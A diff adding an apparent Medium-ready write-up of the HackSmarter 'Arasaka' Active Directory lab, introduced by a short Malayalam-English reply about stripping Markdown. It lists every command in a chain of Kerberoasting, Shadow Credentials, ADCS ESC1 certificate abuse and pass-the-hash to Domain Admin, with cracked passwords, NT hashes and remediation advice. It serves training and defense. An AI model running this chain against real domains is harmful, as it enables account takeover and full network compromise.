@@ -1,0 +1,565 @@
+Sheri, manassilayi! Ninte problem enthanennu vechu: **Git README-ile Markdown syntax (`**`, `#`, `---`, etc.) Medium-il copy cheyyumbol avayum koode pokunnu, athu Medium-il vishamam undakkunnu**. Medium-ile rich text editor-ku vendi **pure text format** aanu venam — Markdown symbols illathe. Njan README-ile content **Medium-ku vendi clean text format**-il thanne tharam, ellam `**`, `#`, `---`, backticks ellam ozhivakki, simple aayi, direct aayi Medium-il paste cheyyam.
+
+---
+
+HackSmarter Arasaka Lab: From Standard User to Domain Admin
+
+Author: Adhithyan B
+GitHub: https://github.com/AADHI-BABU
+LinkedIn: https://www.linkedin.com/in/adhithyan-b-1003862aa/
+Medium: https://medium.com/@aadhibbabu2005
+
+
+Introduction
+
+Hello everyone! In this writeup, I will walk you through the Arasaka lab from HackSmarter. This is an Assumed Breach Active Directory lab, meaning we are given a valid low-privileged domain user credential, and our goal is to escalate all the way to Domain Administrator and capture the root flag.
+
+This writeup is written for beginners. Every command, every tool, and every concept is explained so that even if you are new to Active Directory pentesting, you can follow along.
+
+Let's get started.
+
+
+Lab Information
+
+Lab Name: Arasaka
+Target IP: 10.1.216.113
+Hostname: DC01.hacksmarter.local
+Domain: hacksmarter.local
+Starting User: faraday
+Starting Password: hacksmarter123
+Goal: Escalate to Domain Admin and read the root flag
+
+
+What is an Assumed Breach Lab?
+
+In a normal penetration test, you start from the outside and try to get in. In an Assumed Breach scenario, the client says: pretend an attacker already has this low-privileged user's credentials. How far can they go?
+
+This is realistic because attackers often get a normal user's password through phishing or credential leaks. The real question is: can that normal user become a Domain Admin?
+
+In our lab, we start with username faraday and password hacksmarter123. Our target is the Domain Controller DC01.hacksmarter.local.
+
+
+Network Troubleshooting: Fixing the VPN Routing
+
+Before we could scan anything, we hit a problem.
+
+The Problem
+
+Our first Nmap scan showed all ports filtered. Ping failed. The machine appeared to be down.
+
+Ping statistics: 4 packets transmitted, 0 received, 100% packet loss.
+All 1000 scanned ports are in ignored states.
+Not shown: 1000 filtered tcp ports (no-response).
+
+Why This Happened
+
+When we checked our network interfaces, we saw two VPN interfaces active at the same time. We ran:
+
+ip -brief addr
+
+Output:
+
+tun0   UP   10.200.144.149/16
+tun1   UP   10.200.144.202/16
+
+Then we checked which interface the traffic was using to reach the target:
+
+ip route get 10.1.216.113
+
+Output:
+
+10.1.216.113 dev tun1 src 10.200.144.202
+
+Wait, that looks correct. But earlier, the route table had:
+
+10.1.0.0/16 via 10.200.0.1 dev tun0 metric 200
+
+So all 10.1.x.x traffic was going through tun0, but the target was only reachable through tun1. That is why everything was filtered.
+
+Testing Through the Correct Interface
+
+We tested ping through tun1 directly:
+
+ping -c 2 -I tun1 10.1.216.113
+
+Output:
+
+64 bytes from 10.1.216.113: icmp_seq=1 ttl=126 time=351 ms
+64 bytes from 10.1.216.113: icmp_seq=2 ttl=126 time=261 ms
+
+The target was alive. We just needed to force the traffic through tun1.
+
+The Fix
+
+We added a specific route for the target IP through tun1:
+
+sudo ip route add 10.1.216.113/32 dev tun1
+
+Then we verified:
+
+ip route get 10.1.216.113
+
+Output:
+
+10.1.216.113 dev tun1 src 10.200.144.202
+
+Perfect. Now all traffic to 10.1.216.113 goes through tun1.
+
+Hostname Resolution
+
+Active Directory relies heavily on hostnames, not just IPs. Kerberos tickets are tied to the hostname. So we added the Domain Controller to /etc/hosts:
+
+echo "10.1.216.113  DC01.hacksmarter.local  hacksmarter.local" | sudo tee -a /etc/hosts
+
+We verified it works:
+
+ping -c 1 DC01.hacksmarter.local
+
+Output:
+
+64 bytes from DC01.hacksmarter.local (10.1.216.113): icmp_seq=1 ttl=126 time=262 ms
+
+Now we are ready to enumerate.
+
+
+Initial Enumeration
+
+Nmap: Service Discovery
+
+We ran a full service scan:
+
+nmap -Pn -sC -sV -oN nmap_initial.txt 10.1.216.113
+
+Options used:
+-Pn skips ping because the target blocks ICMP.
+-sC runs default scripts.
+-sV detects service versions.
+-oN saves output to a file.
+
+Key findings:
+
+Port 53, DNS, domain resolution.
+Port 88, Kerberos, authentication.
+Port 135, MSRPC, Windows RPC.
+Port 139, NetBIOS, legacy SMB.
+Port 389 and 636, LDAP and LDAPS, directory services.
+Port 445, SMB, file sharing, signing required.
+Port 464, kpasswd, Kerberos password change.
+Port 593, RPC over HTTP.
+Port 3268 and 3269, Global Catalog LDAP.
+Port 3389, RDP, Remote Desktop.
+Port 5985, WinRM, PowerShell remoting.
+
+The host is DC01, a Windows Server 2022 Domain Controller for hacksmarter.local.
+
+Important note: SMB signing is enabled and required. This means SMB relay attacks are not possible.
+
+SMB Enumeration
+
+We listed SMB shares using faraday's credentials:
+
+smbclient -L //10.1.216.113 -U faraday%hacksmarter123 | tee smb_shares.txt
+
+Result: ADMIN$, C$, IPC$, NETLOGON, SYSVOL.
+
+Faraday only has READ on IPC$, NETLOGON, SYSVOL. No admin shares.
+
+We used NetExec, also known as nxc, to enumerate shares and users:
+
+nxc smb 10.1.216.113 -u faraday -p 'hacksmarter123' --shares --users | tee nxc_smb_enum.txt
+
+Result: 15 domain users were enumerated:
+
+Administrator, Guest, krbtgt, Goro, alt.svc, Yorinobu, Hanako, Faraday, Smasher, Soulkiller.svc, Hellman, kei.svc, Silverhand.svc, Oda, the_emperor.
+
+Some interesting descriptions stood out:
+alt.svc, kei.svc, Silverhand.svc had the description "Trapped for eternity".
+Soulkiller.svc had the description "Certificate managment for soulkiller AI".
+Goro had the description "Loyal to a fault".
+Hanako had the description "Waiting at embers".
+
+LDAP Enumeration
+
+We enumerated users and groups via LDAP:
+
+nxc ldap 10.1.216.113 -u faraday -p 'hacksmarter123' --users --groups | tee nxc_ldap_enum.txt
+
+Key groups:
+Domain Admins has 2 members, including Saburo Arasaka and Administrator.
+Remote Desktop Users has 1 member, Yorinobu.
+Remote Management Users has 1 member, Yorinobu, giving WinRM access.
+Certificate Service DCOM Access has 1 member, the Domain Users group.
+Enterprise Admins has 1 member.
+
+We then enumerated the Domain Admins group members directly:
+
+ldapsearch -x -H ldap://10.1.216.113 -D 'faraday@hacksmarter.local' -w 'hacksmarter123' -b 'DC=hacksmarter,DC=local' '(&(objectClass=group)(cn=Domain Admins))' member | tee domain_admins.txt
+
+Output:
+
+member: CN=Saburo Arasaka,CN=Users,DC=hacksmarter,DC=local
+member: CN=Administrator,CN=Users,DC=hacksmarter,DC=local
+
+We searched for Saburo Arasaka:
+
+ldapsearch -x -H ldap://10.1.216.113 -D 'faraday@hacksmarter.local' -w 'hacksmarter123' -b 'DC=hacksmarter,DC=local' '(cn=Saburo*)' | tee saburo_details.txt
+
+Key finding: Saburo Arasaka has sAMAccountName the_emperor. This is our main target, a Domain Admin.
+
+AS-REP Roasting Check
+
+AS-REP roasting targets users who have Kerberos pre-authentication disabled. We checked:
+
+nxc ldap 10.1.216.113 -u faraday -p 'hacksmarter123' --asreproast asrep.txt
+
+Result: No entries found. No users are vulnerable to AS-REP roasting.
+
+Kerberoasting
+
+Kerberoasting targets service accounts that have an SPN. Any authenticated domain user can request a TGS ticket for a service account, and that ticket is encrypted with the service account's password hash.
+
+nxc ldap 10.1.216.113 -u faraday -p 'hacksmarter123' --kerberoasting kerberoast.txt | tee kerberoast_output.txt
+
+Result: One service account returned an SPN ticket, alt.svc, with SPN AI/blackwall.hacksmarter.local.
+
+This is our first lead.
+
+
+BloodHound Collection and Analysis
+
+Collection
+
+BloodHound maps all Active Directory objects and their permissions, called ACLs. It answers the question: which sequence of permissions leads from my user to Domain Admin?
+
+We collected data with bloodhound-python:
+
+bloodhound-python -u faraday -p 'hacksmarter123' -d hacksmarter.local -ns 10.1.216.113 -c All -o bh_output | tee bloodhound_run.txt
+
+This produced JSON files for users, groups, computers, domains, gpos, ous, and containers.
+
+Analyzing with jq
+
+We used jq to extract interesting ACLs from the JSON files. To find who has permissions over Soulkiller.svc, we first needed its SID. We searched for a SID ending in 1117:
+
+cat bh_output_*_users.json bh_output_*_groups.json bh_output_*_computers.json | jq '.data[] | select(.Aces != null) | select(.Aces[]?.PrincipalSID | test("S-1-5-21-3154413470-3340737026-2748725799-1117")) | {name: .Properties.name, aces: .Aces}'
+
+Important correction: The SID ending in 1117 belongs to Yorinobu, not alt.svc. Always verify which account a SID belongs to.
+
+The real ACL relationships discovered were:
+alt.svc has GenericAll over Yorinobu.
+Yorinobu has GenericWrite over Soulkiller.svc.
+
+We also checked alt.svc's own ACLs:
+
+cat bh_output_*_users.json | jq '.data[] | select(.Properties.samaccountname=="alt.svc") | {name: .Properties.name, aces: .Aces}'
+
+alt.svc has AddKeyCredentialLink inherited from Key Admins, which is useful for Shadow Credentials attacks.
+
+Lesson: PrincipalSID is the authoritative identifier, not the account name.
+
+
+Attack Step 1: Kerberoasting alt.svc
+
+Crack the TGS Hash
+
+We already had the Kerberoast hash for alt.svc. We cracked it with Hashcat:
+
+hashcat -m 13100 kerberoast.txt ~/SecLists/Passwords/Leaked-Databases/rockyou.txt | tee hashcat_kerberoast.txt
+
+The mode 13100 is for Kerberos 5 TGS-REP etype 23.
+
+Result: Password cracked in seconds, babygirl1.
+
+Verify the Credential
+
+nxc smb 10.1.216.113 -u 'alt.svc' -p 'babygirl1' --shares
+
+Result: [+] hacksmarter.local\alt.svc:babygirl1. Valid.
+
+Why This Works
+
+When a domain user requests a service ticket, the KDC encrypts it with the target service account's password hash. Since any authenticated user can request tickets, and the encryption is based on a weak password, the hash can be cracked offline without touching the target's authentication logs.
+
+Defense: Use 25 or more character random passwords for service accounts, or use Group Managed Service Accounts, gMSA.
+
+
+Attack Step 2: Shadow Credentials on Yorinobu
+
+Why Not Kerberoast Yorinobu?
+
+We used targetedKerberoast.py to add an SPN to Yorinobu and extract a TGS hash:
+
+python3 targetedKerberoast.py -v -d hacksmarter.local -u alt.svc -p babygirl1 --request-user yorinobu -o ~/HS@/yorinobu.txt
+
+Then we tried to crack it:
+
+hashcat -m 13100 ~/HS@/yorinobu.txt ~/SecLists/Passwords/Leaked-Databases/rockyou.txt | tee hashcat_yorinobu.txt
+
+Result: Exhausted. The password is not in rockyou. Yorinobu's password is strong.
+
+So we needed a method that does not depend on password strength.
+
+Shadow Credentials Attack
+
+Concept: Active Directory supports key credentials, stored in msDS-KeyCredentialLink, for passwordless authentication such as Windows Hello for Business. If an attacker can write to this attribute, they can add their own public key, then authenticate as the target user using the corresponding private key, without knowing the password.
+
+alt.svc has GenericAll over Yorinobu, which includes write access to msDS-KeyCredentialLink.
+
+certipy-ad shadow auto -u alt.svc@hacksmarter.local -p babygirl1 -account Yorinobu -dc-ip 10.1.216.113
+
+What Certipy does automatically:
+1. Generates a certificate and key pair.
+2. Adds the key credential to Yorinobu's msDS-KeyCredentialLink.
+3. Authenticates as Yorinobu using the certificate.
+4. Requests a TGT.
+5. Retrieves the NT hash via PKINIT.
+6. Removes the key credential as cleanup.
+
+Result: Yorinobu NT hash is 5d21eb21b243284ed2cd8d04ac187c0f.
+
+Verify
+
+nxc smb 10.1.216.113 -u Yorinobu -H 5d21eb21b243284ed2cd8d04ac187c0f
+
+Result: [+] hacksmarter.local\Yorinobu:5d21eb21. Valid.
+
+Why Shadow Credentials is powerful: It works regardless of password complexity. It only requires write access to msDS-KeyCredentialLink.
+
+
+Attack Step 3: Shadow Credentials on Soulkiller.svc
+
+The ACL Path
+
+BloodHound showed Yorinobu has GenericWrite over Soulkiller.svc. Same technique, next hop.
+
+Execute
+
+certipy-ad shadow auto -u Yorinobu@hacksmarter.local -hashes 5d21eb21b243284ed2cd8d04ac187c0f -account Soulkiller.svc -dc-ip 10.1.216.113
+
+Result: Soulkiller.svc NT hash is f4ab68f27303bcb4024650d8fc5f973a.
+
+Why Soulkiller.svc Matters
+
+Its description, "Certificate managment for soulkiller AI", hints at ADCS, Active Directory Certificate Services. In AD environments, a compromised account with enrollment rights over a vulnerable certificate template is often the shortest path to Domain Admin.
+
+
+Attack Step 4: ADCS Enumeration and ESC1
+
+Enumerate Certificate Templates
+
+certipy-ad find -u 'Soulkiller.svc@hacksmarter.local' -hashes f4ab68f27303bcb4024650d8fc5f973a -dc-ip 10.1.216.113 -vulnerable -stdout | tee ~/HS@/certipy_find.txt
+
+Findings:
+CA is hacksmarter-DC01-CA on DC01.hacksmarter.local.
+34 templates total, 12 enabled.
+One vulnerable template: AI_Takeover.
+
+Template AI_Takeover: ESC1 Analysis
+
+Enrollee Supplies Subject: True. Requester chooses the UPN and SID, so they can impersonate anyone.
+Client Authentication: True. The certificate can be used to authenticate.
+Requires Manager Approval: False. No approval needed.
+Authorized Signatures Required: 0. No co-signer needed.
+Enrollment Rights: Soulkiller.svc, Domain Admins, Enterprise Admins. Soulkiller.svc can enroll.
+
+ESC1 definition: A template where the enrollee can supply an arbitrary subject UPN and the certificate is usable for client authentication. This allows a low-privileged user with enrollment rights to obtain a certificate as any domain user, including a Domain Admin.
+
+Request a Certificate as the_emperor
+
+Recall from enumeration: Saburo Arasaka has sAMAccountName the_emperor and is a member of Domain Admins. We impersonate him.
+
+certipy-ad req -u 'Soulkiller.svc@hacksmarter.local' -hashes f4ab68f27303bcb4024650d8fc5f973a -target 'hacksmarter.local' -ca 'hacksmarter-DC01-CA' -template 'AI_Takeover' -upn 'the_emperor@hacksmarter.local' -sid 'S-1-5-21-3154413470-3340737026-2748725799-1601'
+
+Why the sid flag is required: After Microsoft's KB5014754 patch, certificate-to-account binding is enforced. Including the target's SID in the certificate's security extension ensures the certificate maps to the correct account during PKINIT authentication.
+
+Result: the_emperor.pfx saved.
+
+Authenticate with the Certificate
+
+certipy-ad auth -pfx the_emperor.pfx -dc-ip 10.1.216.113
+
+Result:
+
+Got hash for 'the_emperor@hacksmarter.local':
+aad3b435b51404eeaad3b435b51404ee:d87640b0d83dc7f90f5f30bd6789b133
+
+The first part, aad3b435b51404eeaad3b435b51404ee, is an empty LM hash, standard for modern Windows. The second part, d87640b0d83dc7f90f5f30bd6789b133, is the NT hash.
+
+Verify Domain Admin Access
+
+nxc smb 10.1.216.113 -u the_emperor -H d87640b0d83dc7f90f5f30bd6789b133
+
+Result:
+
+[+] hacksmarter.local\the_emperor:d87640b0d83dc7f90f5f30bd6789b133 (Pwn3d!)
+
+Pwn3d confirms administrative access.
+
+
+Attack Step 5: Domain Admin and Root Flag
+
+Remote Shell via Evil-WinRM
+
+evil-winrm -i 10.1.216.113 -u the_emperor -H d87640b0d83dc7f90f5f30bd6789b133
+
+Why Evil-WinRM: WinRM, port 5985, is enabled, and the_emperor is a Domain Admin. Evil-WinRM provides a PowerShell remoting shell using pass-the-hash authentication.
+
+Read the Root Flag
+
+type C:\Users\Administrator\Desktop\root.txt
+
+Root Flag: fcf1dd0f08d1068a2f151fd2ec5ecf05
+
+Confirmation
+
+Get-ChildItem -Path C:\ -Filter "root*" -Recurse -ErrorAction SilentlyContinue
+
+Confirms root.txt exists only at C:\Users\Administrator\Desktop\root.txt, 32 bytes.
+
+
+Full Attack Chain Summary
+
+faraday, a standard user.
+Kerberoasting with SPN AI/blackwall.hacksmarter.local.
+alt.svc, password babygirl1.
+GenericAll over Yorinobu leads to Shadow Credentials.
+Yorinobu, NT hash 5d21eb21.
+GenericWrite over Soulkiller.svc leads to Shadow Credentials.
+Soulkiller.svc, NT hash f4ab68f2.
+ADCS ESC1 on template AI_Takeover with Enrollee Supplies Subject.
+the_emperor, also known as Saburo Arasaka, Domain Admin NT hash d87640b0.
+Evil-WinRM using pass-the-hash.
+root.txt gives fcf1dd0f08d1068a2f151fd2ec5ecf05.
+
+Techniques used:
+Kerberoasting, offline cracking of service account TGS tickets.
+Shadow Credentials, abuse of msDS-KeyCredentialLink via GenericAll or GenericWrite.
+ADCS ESC1, certificate template with enrollee-supplied subject.
+Pass-the-Hash, authenticate with NT hash via WinRM.
+
+
+Credentials Collected
+
+faraday, password hacksmarter123, starting credentials.
+alt.svc, password babygirl1, from Kerberoasting.
+Yorinobu, NT hash 5d21eb21b243284ed2cd8d04ac187c0f, from Shadow Credentials using alt.svc.
+Soulkiller.svc, NT hash f4ab68f27303bcb4024650d8fc5f973a, from Shadow Credentials using Yorinobu.
+the_emperor, NT hash d87640b0d83dc7f90f5f30bd6789b133, from ADCS ESC1 using Soulkiller.svc.
+
+Root flag: fcf1dd0f08d1068a2f151fd2ec5ecf05
+
+
+Key Concepts Explained
+
+Assumed Breach
+A penetration test model where the tester starts with valid low-privileged credentials, simulating an attacker who has already phished or stolen a user's login.
+
+Kerberoasting
+Any authenticated domain user can request a Kerberos TGS ticket for any service account that has an SPN. The ticket is encrypted with the service account's password hash. An attacker captures the ticket and cracks it offline, with no interaction with the target needed. Defense: use long random passwords of 25 or more characters for service accounts, or use Group Managed Service Accounts, gMSA.
+
+Shadow Credentials
+Windows Hello for Business uses msDS-KeyCredentialLink to store public keys for passwordless auth. If an attacker can write to this attribute via GenericAll, GenericWrite, or AddKeyCredentialLink, they can add their own key, authenticate as the target via PKINIT, and retrieve the NT hash without knowing the password. Defense: restrict write access to msDS-KeyCredentialLink and audit ACLs on user objects.
+
+ADCS ESC1
+A misconfigured certificate template that allows the requester to specify an arbitrary Subject Alternative Name UPN and is usable for client authentication. Combined with enrollment rights, this lets an attacker request a certificate as any user and authenticate as them. Defense: remove Enrollee Supplies Subject from templates, require manager approval, restrict enrollment rights, and enforce SID binding with KB5014754.
+
+Pass-the-Hash
+Windows authentication can use an NT hash directly, without the plaintext password, in NTLM authentication. Tools like Evil-WinRM and NetExec support the H flag with the hash to authenticate. Defense: enable Credential Guard, disable NTLM where possible, and enforce Kerberos.
+
+BloodHound
+A tool that collects Active Directory data such as users, groups, computers, GPOs, ACLs, and sessions, and visualizes attack paths. It answers the question: which sequence of permissions leads from my user to Domain Admin?
+
+NetExec, also known as nxc
+A Swiss-army knife for network enumeration and exploitation. It supports SMB, LDAP, WinRM, RDP, and more. It replaces CrackMapExec.
+
+Certipy
+A tool for enumerating and exploiting ADCS, Active Directory Certificate Services. It supports finding vulnerable templates with find, requesting certificates with req, authenticating with certificates with auth, and Shadow Credentials with shadow.
+
+
+Lessons Learned and Remediation
+
+Weak service account password, alt.svc with babygirl1, was Kerberoastable and led to initial escalation. Remediation: use 25 or more character random passwords or gMSA.
+
+Excessive ACL: alt.svc has GenericAll over Yorinobu, allowing Shadow Credentials and account takeover. Remediation: apply least privilege and audit ACLs.
+
+Excessive ACL: Yorinobu has GenericWrite over Soulkiller.svc, allowing Shadow Credentials and service account takeover. Remediation: remove unnecessary write permissions.
+
+ADCS ESC1 on AI_Takeover template allowed any enrollee to impersonate Domain Admin. Remediation: remove Enrollee Supplies Subject, require approval, restrict enrollment.
+
+Service account with certificate enrollment rights gave a direct path to Domain Admin via ESC1. Remediation: restrict enrollment to privileged accounts only.
+
+Weak starting password, faraday with hacksmarter123, gave initial foothold. Remediation: enforce strong password policy.
+
+
+All Commands Used
+
+Network Setup:
+ip -brief addr
+ip route get 10.1.216.113
+ping -c 2 -I tun1 10.1.216.113
+sudo ip route add 10.1.216.113/32 dev tun1
+echo "10.1.216.113  DC01.hacksmarter.local  hacksmarter.local" | sudo tee -a /etc/hosts
+
+Enumeration:
+nmap -Pn -sC -sV -oN nmap_initial.txt 10.1.216.113
+smbclient -L //10.1.216.113 -U faraday%hacksmarter123 | tee smb_shares.txt
+nxc smb 10.1.216.113 -u faraday -p 'hacksmarter123' --shares --users | tee nxc_smb_enum.txt
+nxc ldap 10.1.216.113 -u faraday -p 'hacksmarter123' --users --groups | tee nxc_ldap_enum.txt
+ldapsearch -x -H ldap://10.1.216.113 -D 'faraday@hacksmarter.local' -w 'hacksmarter123' -b 'DC=hacksmarter,DC=local' '(&(objectClass=group)(cn=Domain Admins))' member | tee domain_admins.txt
+ldapsearch -x -H ldap://10.1.216.113 -D 'faraday@hacksmarter.local' -w 'hacksmarter123' -b 'DC=hacksmarter,DC=local' '(cn=Saburo*)' | tee saburo_details.txt
+ldapsearch -x -H ldap://10.1.216.113 -D 'faraday@hacksmarter.local' -w 'hacksmarter123' -b 'DC=hacksmarter,DC=local' '(objectClass=user)' sAMAccountName cn description memberOf | tee all_users_ldap.txt
+nxc ldap 10.1.216.113 -u faraday -p 'hacksmarter123' --asreproast asrep.txt | tee asrep_output.txt
+nxc ldap 10.1.216.113 -u faraday -p 'hacksmarter123' --kerberoasting kerberoast.txt | tee kerberoast_output.txt
+
+BloodHound:
+bloodhound-python -u faraday -p 'hacksmarter123' -d hacksmarter.local -ns 10.1.216.113 -c All -o bh_output | tee bloodhound_run.txt
+cat bh_output_*_users.json | jq '.data[] | select(.Properties.samaccountname=="alt.svc") | {name: .Properties.name, aces: .Aces}'
+cat bh_output_*_users.json bh_output_*_groups.json bh_output_*_computers.json | jq '.data[] | select(.Aces != null) | select(.Aces[]?.PrincipalSID | test("S-1-5-21-3154413470-3340737026-2748725799-1117")) | {name: .Properties.name, aces: .Aces}'
+
+Kerberoasting:
+hashcat -m 13100 kerberoast.txt ~/SecLists/Passwords/Leaked-Databases/rockyou.txt | tee hashcat_kerberoast.txt
+nxc smb 10.1.216.113 -u 'alt.svc' -p 'babygirl1' --shares
+
+Targeted Kerberoasting, attempted on Yorinobu but uncracked:
+git clone https://github.com/ShutdownRepo/targetedKerberoast.git
+cd targetedKerberoast
+python3 -m venv venv && source venv/bin/activate
+pip install -r requirements.txt
+python3 targetedKerberoast.py -v -d hacksmarter.local -u alt.svc -p babygirl1 --request-user yorinobu -o ~/HS@/yorinobu.txt
+hashcat -m 13100 ~/HS@/yorinobu.txt ~/SecLists/Passwords/Leaked-Databases/rockyou.txt
+
+Shadow Credentials:
+certipy-ad shadow auto -u alt.svc@hacksmarter.local -p babygirl1 -account Yorinobu -dc-ip 10.1.216.113
+nxc smb 10.1.216.113 -u Yorinobu -H 5d21eb21b243284ed2cd8d04ac187c0f
+certipy-ad shadow auto -u Yorinobu@hacksmarter.local -hashes 5d21eb21b243284ed2cd8d04ac187c0f -account Soulkiller.svc -dc-ip 10.1.216.113
+
+ADCS ESC1:
+certipy-ad find -u 'Soulkiller.svc@hacksmarter.local' -hashes f4ab68f27303bcb4024650d8fc5f973a -dc-ip 10.1.216.113 -vulnerable -stdout | tee ~/HS@/certipy_find.txt
+certipy-ad req -u 'Soulkiller.svc@hacksmarter.local' -hashes f4ab68f27303bcb4024650d8fc5f973a -target 'hacksmarter.local' -ca 'hacksmarter-DC01-CA' -template 'AI_Takeover' -upn 'the_emperor@hacksmarter.local' -sid 'S-1-5-21-3154413470-3340737026-2748725799-1601'
+certipy-ad auth -pfx the_emperor.pfx -dc-ip 10.1.216.113
+nxc smb 10.1.216.113 -u the_emperor -H d87640b0d83dc7f90f5f30bd6789b133
+
+Root Flag:
+evil-winrm -i 10.1.216.113 -u the_emperor -H d87640b0d83dc7f90f5f30bd6789b133
+type C:\Users\Administrator\Desktop\root.txt
+
+
+Conclusion
+
+This lab was a great example of a realistic Active Directory attack chain. Kerberoasting got us from a standard user to a service account. Shadow Credentials let us move through accounts even when passwords were strong. ADCS ESC1 was the final misconfiguration that allowed us to impersonate a Domain Admin. Pass-the-Hash gave us a shell and the root flag.
+
+The key lesson is that permissions matter as much as passwords. Even strong passwords do not help if an attacker can abuse ACLs to write to sensitive attributes like msDS-KeyCredentialLink, or enroll in a vulnerable certificate template.
+
+I hope this writeup helped you understand the full attack chain. If you have any questions, feel free to reach out.
+
+Happy hacking!
+
+
+Author: Adhithyan B
+GitHub: https://github.com/AADHI-BABU
+LinkedIn: https://www.linkedin.com/in/adhithyan-b-1003862aa/
+Medium: https://medium.com/@aadhibbabu2005
+
+Lab completed. Root flag: fcf1dd0f08d1068a2f151fd2ec5ecf05
+
+This writeup documents a legal, authorized penetration test conducted inside the HackSmarter lab environment. All techniques are for educational purposes only.
